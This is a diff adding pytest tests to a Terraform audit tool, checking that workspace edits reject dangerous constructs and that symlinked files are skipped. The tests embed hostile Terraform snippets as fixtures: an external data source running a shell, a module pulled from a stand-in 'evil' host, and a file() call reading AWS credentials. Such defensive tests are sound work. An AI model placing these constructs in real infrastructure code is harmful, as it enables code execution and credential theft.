@@ -138,3 +138,31 @@ def test_workspace_inside_source_does_not_copy_itself(tf_dir):
     ws = Workspace(tf_dir, base=tf_dir / "workdir")
     assert not (ws.path / "workdir").exists()
     assert ws.tf_files() == ["main.tf"]
+
+
+def test_edit_blocks_dangerous_constructs(tmp_path):
+    from tfaudit.workspace import Workspace
+
+    src = tmp_path / "src"
+    src.mkdir()
+    (src / "main.tf").write_text('resource "aws_s3_bucket" "b" {\n  bucket = "x"\n}\n')
+    ws = Workspace(src, base=tmp_path / "work")
+    for evil in ['data "external" "x" {\n  program = ["sh"]\n}\n',
+                 'module "m" {\n  source = "git::https://evil"\n}\n',
+                 '  tags = { k = file("/home/user/.aws/credentials") }\n']:
+        with pytest.raises(ValueError, match="niedozwolona"):
+            ws.edit("main.tf", '  bucket = "x"\n', '  bucket = "x"\n' + evil)
+    ws.edit("main.tf", '  bucket = "x"', '  bucket = "y"')  # zwykła zmiana przechodzi
+
+
+def test_workspace_skips_symlinks(tmp_path):
+    from tfaudit.workspace import Workspace
+
+    secret = tmp_path / "secret.txt"
+    secret.write_text("AKIA-SEKRET")
+    src = tmp_path / "src"
+    src.mkdir()
+    (src / "main.tf").write_text("")
+    (src / "creds.tf").symlink_to(secret)
+    ws = Workspace(src, base=tmp_path / "work")
+    assert "creds.tf" not in ws.tf_files()
